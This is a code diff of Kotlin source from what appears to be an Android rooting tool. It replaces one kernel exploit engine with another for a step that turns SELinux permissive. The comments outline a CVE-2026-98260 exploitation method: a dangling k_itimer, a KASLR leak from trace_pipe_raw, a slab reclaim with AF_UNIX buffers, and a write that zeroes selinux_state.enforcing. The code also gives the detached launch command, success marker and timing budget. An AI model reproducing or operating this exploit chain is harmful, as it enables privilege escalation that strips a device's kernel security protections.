@@ -120,19 +120,23 @@ object ChainSpec {
     const val SU_PROBE_TIMEOUT_MS = 20_000L
 
     /**
-     * step 1 -- W1, from the app's own engine.
+     * step 1 -- the chain's SELinux step, from the app's own engine.
      *
-     * The runbook drove the device-side script `$DEVICE_DIR/w1.sh`, which ran whatever
-     * `ghostlock` happened to be sitting in `/data/local/tmp` (measured: the 2026-09-28 push,
-     * whose early-exit gate still said 50%). The app now ships the engine itself
-     * (`libghostlock.so`) and does what the script did -- see [W1Stage]: sync the engine and
-     * the profile into [DEVICE_DIR], start it detached with `setsid`, and watch the log for
-     * the landing marker. The script is kept only as the historical reference.
+     * This used to run the CVE-2026-43499 write core (`libghostlock.so`, the engine that
+     * forged the PI waiter and wrote to `selinux_enforcing` through its linear-map alias).
+     * 43499 is fixed in the 5.15.197 OTA, so the step now runs the CVE-2026-98260 engine
+     * (`libghost98260.so`, see `tools/w98260/`) instead: it plants a dangling `k_itimer`,
+     * leaks the KASLR slide from `trace_pipe_raw`, reclaims the freed order-1 slab with
+     * AF_UNIX socket buffers and reaps it so `rb_erase()` zeroes
+     * `selinux_state.enforcing` -- the target resolved from the leaked slide, so no
+     * per-device alias delta is involved. See [W1Stage].
+     *
+     * The runbook's device-side script is kept only as the historical reference.
      */
     const val SCRIPT_W1 = "$DEVICE_DIR/w1.sh"
 
     /** Where the app's own engine/profile/log live (never the user's manual runbook files). */
-    const val W1_ENGINE = "$DEVICE_DIR/gl-engine"
+    const val W1_ENGINE = "$DEVICE_DIR/gl-engine-98260"
     const val W1_PROFILE = "$DEVICE_DIR/gl-profile.bin"
     const val W1_LOG = "$DEVICE_DIR/gl-w1.log"
 
@@ -219,40 +223,41 @@ object ChainSpec {
     /** How many commands [selinuxRepairCommands] holds (for the failure summary). */
     const val KREAD_STEPS = 3
 
-    /** The line the engine prints when the forged PI state is in place. */
-    const val W1_LANDED_MARKER = "Write 1 complete"
+    /** The line the 98260 engine prints after `/sys/fs/selinux/enforce` reads 0. */
+    const val W1_LANDED_MARKER = "PROVEN"
 
-    /** The process name of the parked engine (`comm` of [W1_ENGINE]). */
-    const val W1_ENGINE_COMM = "gl-engine"
+    /** The process name of the engine (`comm` of [W1_ENGINE], 15 chars max). */
+    const val W1_ENGINE_COMM = "gl-engine-98260"
 
     /**
-     * The start command, verbatim from `w1.sh`'s env/args, with three differences that the
-     * script's own warnings demand: the engine and the profile are the app's files, the log
-     * goes to [W1_LOG], and `setsid` detaches the process so the adb shell session can end
-     * without taking the parked engine with it.
+     * The start command. The 98260 engine takes no profile: it calibrates the kmem event ids
+     * and derives the KASLR slide itself from `trace_pipe_raw`, then runs its `sel` stage.
+     * `setsid` still detaches it so the adb shell session can end without taking it down;
+     * the log still goes to a file, never a pipe.
      */
     const val W1_START =
         "cd $DEVICE_DIR; " +
-            "export GHOSTLOCK_HOME=$DEVICE_DIR GHOSTLOCK_W1_ONLY=1 " +
-            "GHOSTLOCK_PARK_AFTER_W1=1 GHOSTLOCK_MCAST_SOCKET=tcp6; " +
             "rm -f $W1_LOG; " +
-            "setsid $W1_ENGINE --profile $W1_PROFILE >$W1_LOG 2>&1 &"
+            "setsid $W1_ENGINE sel >$W1_LOG 2>&1 &"
 
-    /** Marker for [NON_IDEMPOTENT]: starting W1 twice forges a second waiter. */
-    const val W1_START_MARK = "GHOSTLOCK_PARK_AFTER_W1"
+    /** Marker for [NON_IDEMPOTENT]: each run plants a new dangling timer node. */
+    const val W1_START_MARK = "98260SEL"
 
-    /** The script waited 90 x 1s for the marker; the landing itself takes ~11-17s. */
-    const val W1_DEADLINE_MS = 90_000L
-    const val W1_POLL_MS = 1_000L
+    /**
+     * The engine runs up to six plant attempts; a hit takes ~40-90s on the handset, a miss
+     * can burn several minutes. The old 90s budget was for the parked-waiter engine only.
+     */
+    const val W1_DEADLINE_MS = 420_000L
+    const val W1_POLL_MS = 2_000L
 
     /** An engine that dies this early never had a chance to land. */
-    const val W1_EARLY_EXIT_MS = 5_000L
+    const val W1_EARLY_EXIT_MS = 15_000L
 
     /** How long the engine's log must stand still before a missing pid means "it died". */
-    const val W1_STALL_MS = 5_000L
+    const val W1_STALL_MS = 30_000L
 
-    /** W1 parks a forged waiter and waits for the engine's marker; give it real headroom. */
-    const val W1_TIMEOUT_MS = 240_000L
+    /** Headroom for the whole SELinux step (the engine may run all six plants). */
+    const val W1_TIMEOUT_MS = 480_000L
 
     /**
      * step 5: `service.adb.tcp.port` is `adbd_config_prop` -- only the adbd domain may set it.
@@ -1174,7 +1179,7 @@ class RootChain(
         if (!ok) return false
 
         // step 2: W1 ---------------------------------------------------------------
-        ok = step(ChainStep.W1, "GHOSTLOCK_W1_ONLY + GHOSTLOCK_PARK_AFTER_W1") {
+        ok = step(ChainStep.W1, "CVE-2026-98260 -> SELinux permissive") {
             if (w1AlreadyDone) {
                 return@step "enforce=${boot.enforce} + Seccomp=${boot.seccomp} ⇒ W1 已做过，跳过"
             }
